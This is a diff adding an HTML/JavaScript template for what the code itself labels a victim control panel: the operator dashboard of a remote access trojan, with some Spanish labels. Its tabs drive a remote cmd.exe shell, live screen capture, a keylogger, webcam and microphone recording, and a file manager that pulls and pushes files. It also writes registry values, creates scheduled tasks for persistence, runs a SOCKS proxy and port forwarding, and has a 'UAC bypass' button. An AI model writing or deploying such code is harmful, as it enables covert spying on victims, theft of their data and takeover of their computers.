@@ -1,0 +1,330 @@
+{% extends "base.html" %}{% block title %}Remote{% endblock %}
+{% block body %}
+<div class="page-header">
+  <h1 class="page-title">{{ v.host }}</h1>
+  <p class="page-description">{{ v.user }} - {{ v.ip }} - {{ v.os }} -
+    <span id="st" class="badge {{ 'badge-on' if alive(v) else 'badge-off' }}">{{ 'ONLINE' if alive(v) else 'OFFLINE' }}</span></p>
+</div>
+<div class="card mb-2"><div class="kv">
+  <dt>Build</dt><dd>{{ v.build_id }}</dd><dt>Env</dt><dd>{{ v.env }}</dd>
+  <dt>Elevated</dt><dd>{{ 'YES' if v.elevated else 'NO' }}</dd>
+  <dt>Last seen</dt><dd id="ls">{{ v.last_seen }}</dd>
+</div></div>
+
+<div class="tabs" id="tabs">
+  <div class="tab active" data-p="term-p">Console</div>
+  <div class="tab" data-p="scr-p">Screen</div>
+  <div class="tab" data-p="files-p">File manager</div>
+  <div class="tab" data-p="proc-p">Processes</div>
+  <div class="tab" data-p="svc-p">Services</div>
+  <div class="tab" data-p="reg-p">Registry</div>
+  <div class="tab" data-p="task-p">Tasks</div>
+  <div class="tab" data-p="key-p">Keylogger</div>
+  <div class="tab" data-p="net-p">Network</div>
+  <div class="tab" data-p="cam-p">Webcam / Mic</div>
+  <div class="tab" data-p="sys-p">System</div>
+</div>
+
+<div class="pane active" id="term-p">
+  <div class="toolbar mb-2">
+    <button class="btn btn-primary btn-sm" onclick="ptyOpen()">Attach</button>
+    <button class="btn btn-secondary btn-sm" onclick="ptyClose()">Detach</button>
+    <button class="btn btn-ghost btn-sm" onclick="document.getElementById('term').textContent=''">Clear</button>
+    <span class="text-muted" style="font-size:12px">PTY sobre cmd.exe</span>
+  </div>
+  <div id="term"></div>
+  <form class="toolbar mt-2" onsubmit="event.preventDefault();ptySend(this.c.value);this.c.value=''">
+    <input class="form-input" name="c" placeholder="comando" style="flex:1" autocomplete="off">
+    <button class="btn btn-primary btn-sm">Send</button>
+  </form>
+</div>
+
+<div class="pane" id="scr-p">
+  <div class="toolbar mb-2">
+    <button class="btn btn-primary btn-sm" onclick="streamOn()">Start stream</button>
+    <button class="btn btn-secondary btn-sm" onclick="streamOff()">Stop</button>
+    <select class="form-select" id="fps" style="max-width:120px"><option>1</option><option selected>2</option><option>4</option><option>8</option></select>
+    <select class="form-select" id="wid" style="max-width:140px"><option>640</option><option selected>960</option><option>1280</option></select>
+  </div>
+  <img id="screen" alt="live">
+  <div class="toolbar mt-2">
+    <button class="btn btn-secondary btn-sm" onclick="shot()">Single screenshot</button>
+  </div>
+</div>
+
+<div class="pane" id="files-p">
+  <div class="toolbar mb-2">
+    <input class="form-input" id="path" placeholder="C:\Users" style="flex:1">
+    <button class="btn btn-secondary btn-sm" onclick="treeLoad(document.getElementById('path').value)">Go</button>
+    <button class="btn btn-ghost btn-sm" onclick="treeLoad('')">Home</button>
+  </div>
+  <div class="toolbar mb-2">
+    <input type="file" id="up" class="form-input" style="max-width:280px">
+    <button class="btn btn-primary btn-sm" onclick="upload()">Upload here</button>
+    <button class="btn btn-warning btn-sm" onclick="mkdir()">New folder</button>
+  </div>
+  <div class="tree" id="tree"></div>
+</div>
+
+<div class="pane" id="proc-p">
+  <div class="toolbar mb-2"><button class="btn btn-secondary btn-sm" onclick="loadProcs()">Refresh</button>
+    <input class="form-input" id="pf" placeholder="filtrar" style="max-width:240px" oninput="filter('pt',this.value)"></div>
+  <div class="card"><table class="table"><thead><tr><th>PID</th><th>Nombre</th><th>Mem</th><th></th></tr></thead>
+  <tbody id="pt"></tbody></table></div>
+</div>
+
+<div class="pane" id="svc-p">
+  <div class="toolbar mb-2"><button class="btn btn-secondary btn-sm" onclick="loadSvcs()">Refresh</button></div>
+  <div class="card"><table class="table"><thead><tr><th>Servicio</th><th>Estado</th><th></th></tr></thead>
+  <tbody id="sv"></tbody></table></div>
+</div>
+
+<div class="pane" id="reg-p">
+  <div class="toolbar mb-2">
+    <select class="form-select" id="hive" style="max-width:110px"><option>HKCU</option><option>HKLM</option></select>
+    <input class="form-input" id="sub" placeholder="Software\Microsoft\Windows" style="flex:1">
+    <button class="btn btn-primary btn-sm" onclick="regRead()">Read</button>
+  </div>
+  <div class="toolbar mb-2">
+    <input class="form-input" id="rv" placeholder="value name" style="max-width:200px">
+    <input class="form-input" id="rd" placeholder="data" style="flex:1">
+    <button class="btn btn-secondary btn-sm" onclick="regWrite()">Write</button>
+  </div>
+  <div class="card"><table class="table"><thead><tr><th>Nombre</th><th>Valor</th></tr></thead>
+  <tbody id="rt"></tbody></table></div>
+</div>
+
+<div class="pane" id="task-p">
+  <div class="toolbar mb-2"><button class="btn btn-secondary btn-sm" onclick="loadTasks()">Refresh</button></div>
+  <div class="toolbar mb-2">
+    <input class="form-input" id="tn" placeholder="nombre" style="max-width:180px">
+    <input class="form-input" id="tc" placeholder="comando" style="flex:1">
+    <select class="form-select" id="ts" style="max-width:130px"><option>ONLOGON</option><option>DAILY</option><option>ONIDLE</option></select>
+    <button class="btn btn-primary btn-sm" onclick="taskAdd()">Create</button>
+  </div>
+  <div class="card"><table class="table"><thead><tr><th>Nombre</th><th>Proximo</th><th>Estado</th><th></th></tr></thead>
+  <tbody id="tk"></tbody></table></div>
+</div>
+
+<div class="pane" id="key-p">
+  <div class="toolbar mb-2">
+    <button class="btn btn-primary btn-sm" onclick="rpc('keylog_start')">Start</button>
+    <button class="btn btn-secondary btn-sm" onclick="rpc('keylog_stop')">Stop</button>
+    <button class="btn btn-ghost btn-sm" onclick="document.getElementById('kb').innerHTML=''">Clear</button>
+  </div>
+  <div class="card" id="kb"></div>
+</div>
+
+<div class="pane" id="net-p">
+  <div class="card mb-2"><div class="card-header"><span class="card-title">SOCKS5</span></div>
+    <div class="toolbar"><input class="form-input" id="sport" value="1080" style="max-width:120px">
+      <button class="btn btn-primary btn-sm" onclick="rpc('socks_start',{port:+document.getElementById('sport').value})">Start</button>
+      <button class="btn btn-secondary btn-sm" onclick="rpc('socks_stop')">Stop</button></div>
+    <p class="text-muted mt-1" style="font-size:12px">El proxy escucha en la victima. Para usarlo desde afuera necesitas un forward o un tunel.</p>
+  </div>
+  <div class="card"><div class="card-header"><span class="card-title">Port forward</span></div>
+    <div class="toolbar">
+      <input class="form-input" id="lp" placeholder="local port" style="max-width:120px">
+      <input class="form-input" id="rh" placeholder="rhost" style="max-width:180px">
+      <input class="form-input" id="rp" placeholder="rport" style="max-width:100px">
+      <button class="btn btn-primary btn-sm" onclick="fwd()">Add</button>
+    </div>
+  </div>
+</div>
+
+<div class="pane" id="cam-p">
+  <div class="toolbar mb-2">
+    <button class="btn btn-primary btn-sm" onclick="webcam()">Webcam</button>
+    <input class="form-input" id="secs" value="5" style="max-width:90px">
+    <button class="btn btn-secondary btn-sm" onclick="mic()">Mic</button>
+  </div>
+  <div id="media"></div>
+</div>
+
+<div class="pane" id="sys-p">
+  <div class="toolbar mb-2">
+    <button class="btn btn-secondary btn-sm" onclick="rpc('sysinfo').then(r=>document.getElementById('si').textContent=r.output||r)">sysinfo</button>
+    <button class="btn btn-warning btn-sm" onclick="rpc('uac',{cmd:'cmd.exe /c start cmd.exe'})">UAC bypass</button>
+    <button class="btn btn-danger btn-sm" onclick="rpc('kill')">Kill agent</button>
+  </div>
+  <pre id="si" class="card" style="padding:14px;white-space:pre-wrap"></pre>
+</div>
+{% endblock %}
+{% block scripts %}<script>
+const VID = '{{ v.id }}';
+const $ = id => document.getElementById(id);
+let since = 0, liveTimer = null, lastFrame = '';
+
+async function rpc(cmd, args) {
+  try {
+    const r = await fetch('/dashboard/api/rpc/' + VID + '?cmd=' + encodeURIComponent(cmd) +
+      '&args=' + encodeURIComponent(JSON.stringify(args || {})));
+    const j = await r.json();
+    if (j && j.queued) return { output: '(encolado, sin canal WS)' };
+    return j || {};
+  } catch (e) { return { output: 'ERR ' + e.message }; }
+}
+
+document.querySelectorAll('.tab').forEach(t => t.onclick = () => {
+  document.querySelectorAll('.tab').forEach(x => x.classList.remove('active'));
+  document.querySelectorAll('.pane').forEach(x => x.classList.remove('active'));
+  t.classList.add('active'); $(t.dataset.p).classList.add('active');
+  if (t.dataset.p === 'proc-p') loadProcs();
+  if (t.dataset.p === 'svc-p') loadSvcs();
+  if (t.dataset.p === 'task-p') loadTasks();
+  if (t.dataset.p === 'files-p' && !$('tree').innerHTML) treeLoad('');
+});
+
+async function ptyOpen() { await rpc('pty_open'); $('term').textContent = ''; }
+async function ptyClose() { await rpc('pty_close'); }
+async function ptySend(v) {
+  if (!v) return;
+  $('term').textContent += '\n> ' + v + '\n';
+  await rpc('pty_in', { data: v });
+  $('term').scrollTop = 1e9;
+}
+
+async function streamOn() { await rpc('stream_start', { fps: +$('fps').value, w: +$('wid').value }); }
+async function streamOff() { await rpc('stream_stop'); }
+async function shot() {
+  const r = await rpc('screenshot');
+  if (r.output) $('screen').src = 'data:image/png;base64,' + r.output;
+}
+
+async function treeLoad(path) {
+  const r = await rpc('ls_json', { path });
+  let d;
+  try { d = JSON.parse(r.output); } catch (e) {
+    $('tree').innerHTML = '<div class="tree-row">' + (r.output || 'error') + '</div>'; return;
+  }
+  $('path').value = d.path;
+  let html = '';
+  if (d.parent && d.parent !== d.path) {
+    html += '<div class="tree-row dir" onclick="treeLoad(\'' + d.parent.replace(/\\/g, '\\\\') + '\')"><span class="nm">..</span></div>';
+  }
+  for (const it of d.items) {
+    const p = (d.path.endsWith('\\') ? d.path : d.path + '\\') + it.n;
+    const esc = p.replace(/\\/g, '\\\\').replace(/'/g, "\\'");
+    if (it.d) {
+      html += '<div class="tree-row dir" onclick="treeLoad(\'' + esc + '\')"><span class="nm">' + it.n + '</span>' +
+        '<button class="btn btn-ghost btn-sm" onclick="event.stopPropagation();del(\'' + esc + '\')">del</button></div>';
+    } else {
+      html += '<div class="tree-row"><span class="nm">' + it.n + '</span><span class="sz">' + (it.s / 1024).toFixed(1) + ' KB</span>' +
+        '<button class="btn btn-secondary btn-sm" onclick="pull(\'' + esc + '\')">pull</button>' +
+        '<button class="btn btn-ghost btn-sm" onclick="del(\'' + esc + '\')">del</button></div>';
+    }
+  }
+  $('tree').innerHTML = html || '<div class="tree-row">vacio</div>';
+}
+async function pull(path) {
+  const r = await fetch('/dashboard/fetch/' + VID, { method: 'POST',
+    headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ path }) });
+  const j = await r.json();
+  if (j.ok) location.href = '/dashboard/files/' + j.fid;
+  else alert(j.err || 'fallo');
+}
+async function del(path) {
+  if (!confirm('Borrar ' + path + '?')) return;
+  await rpc('del', { path }); treeLoad($('path').value);
+}
+async function mkdir() {
+  const n = prompt('Nombre de carpeta');
+  if (!n) return;
+  const p = $('path').value.replace(/\\$/, '') + '\\' + n;
+  await rpc('write_chunk', { path: p + '\\.keep', offset: 0, b64: '', total: 0 });
+  treeLoad($('path').value);
+}
+async function upload() {
+  const f = $('up').files[0];
+  if (!f) return;
+  const fd = new FormData();
+  fd.append('path', $('path').value.replace(/\\$/, '') + '\\' + f.name);
+  fd.append('file', f);
+  const r = await (await fetch('/dashboard/push/' + VID, { method: 'POST', body: fd })).json();
+  alert(r.ok ? 'subido ' + r.size + 'b' : 'fallo');
+  treeLoad($('path').value);
+}
+
+async function loadProcs() {
+  const r = await rpc('ps'); let rows = [];
+  try { rows = JSON.parse(r.output); } catch (e) {}
+  $('pt').innerHTML = rows.map(p =>
+    '<tr><td class="text-mono">' + p.pid + '</td><td>' + p.name + '</td><td class="text-muted">' + p.mem + '</td>' +
+    '<td><button class="btn btn-danger btn-sm" onclick="rpc(\'kill_pid\',{pid:' + p.pid + '})">kill</button></td></tr>'
+  ).join('') || '<tr><td colspan="4" class="text-muted">sin datos</td></tr>';
+}
+async function loadSvcs() {
+  const r = await rpc('svc_list'); let rows = [];
+  try { rows = JSON.parse(r.output); } catch (e) {}
+  $('sv').innerHTML = rows.map(s =>
+    '<tr><td>' + (s.display || s.name) + '</td><td class="text-muted">' + (s.state || '?') + '</td>' +
+    '<td><button class="btn btn-secondary btn-sm" onclick="rpc(\'svc_start\',{name:\'' + s.name + '\'})">start</button> ' +
+    '<button class="btn btn-danger btn-sm" onclick="rpc(\'svc_stop\',{name:\'' + s.name + '\'})">stop</button></td></tr>'
+  ).join('') || '<tr><td colspan="3" class="text-muted">sin datos</td></tr>';
+}
+async function regRead() {
+  const r = await rpc('reg_read', { hive: $('hive').value, subkey: $('sub').value });
+  let rows = [];
+  try { rows = JSON.parse(r.output); } catch (e) {
+    $('rt').innerHTML = '<tr><td colspan="2">' + (r.output || '') + '</td></tr>'; return;
+  }
+  $('rt').innerHTML = rows.map(x =>
+    '<tr><td class="text-mono">' + x.name + '</td><td class="text-mono" style="word-break:break-all">' + x.value + '</td></tr>'
+  ).join('');
+}
+async function regWrite() {
+  await rpc('reg_write', { hive: $('hive').value, subkey: $('sub').value, value: $('rv').value, data: $('rd').value });
+  regRead();
+}
+async function loadTasks() {
+  const r = await rpc('task_list'); let rows = [];
+  try { rows = JSON.parse(r.output); } catch (e) {}
+  $('tk').innerHTML = rows.map(t =>
+    '<tr><td class="text-mono">' + t.name + '</td><td class="text-muted">' + (t.next || '') + '</td><td class="text-muted">' + (t.status || '') + '</td>' +
+    '<td><button class="btn btn-danger btn-sm" onclick="rpc(\'task_del\',{name:\'' + t.name + '\'}).then(loadTasks)">del</button></td></tr>'
+  ).join('') || '<tr><td colspan="4" class="text-muted">sin datos</td></tr>';
+}
+async function taskAdd() {
+  await rpc('task_add', { name: $('tn').value, cmd: $('tc').value, sched: $('ts').value });
+  loadTasks();
+}
+function filter(id, q) {
+  q = q.toLowerCase();
+  document.querySelectorAll('#' + id + ' tr').forEach(tr => {
+    tr.style.display = tr.textContent.toLowerCase().includes(q) ? '' : 'none';
+  });
+}
+async function webcam() {
+  const r = await rpc('webcam');
+  if (r.output && r.output.startsWith('/9j')) $('media').innerHTML = '<img src="data:image/jpeg;base64,' + r.output + '" style="max-width:100%;border-radius:8px">';
+  else $('media').textContent = r.output;
+}
+async function mic() {
+  const r = await rpc('mic', { secs: +$('secs').value });
+  if (r.output && r.output.startsWith('UklG')) $('media').innerHTML = '<audio controls src="data:audio/wav;base64,' + r.output + '"></audio>';
+  else $('media').textContent = r.output;
+}
+async function fwd() {
+  const r = await rpc('forward', { lport: +$('lp').value, rhost: $('rh').value, rport: +$('rp').value });
+  alert(r.output || 'ok');
+}
+
+async function live() {
+  try {
+    const r = await (await fetch('/dashboard/api/victim/' + VID + '/live?since=' + since)).json();
+    $('st').textContent = r.online ? 'ONLINE' : 'OFFLINE';
+    $('st').className = 'badge ' + (r.online ? 'badge-on' : 'badge-off');
+    if (r.frame && r.frame !== lastFrame) { lastFrame = r.frame; $('screen').src = 'data:image/jpeg;base64,' + r.frame; }
+    if (r.pty) { $('term').textContent = r.pty; $('term').scrollTop = 1e9; }
+    for (const k of r.keys || []) {
+      since = Math.max(since, k.id);
+      const d = document.createElement('div');
+      d.className = 'log-line';
+      d.innerHTML = '<time>' + (k.window || '?') + '</time>' + k.data.replace(/</g, '<');
+      $('kb').prepend(d);
+    }
+  } catch (e) {}
+  liveTimer = setTimeout(live, 700);
+}
+live();
+</script>{% endblock %}
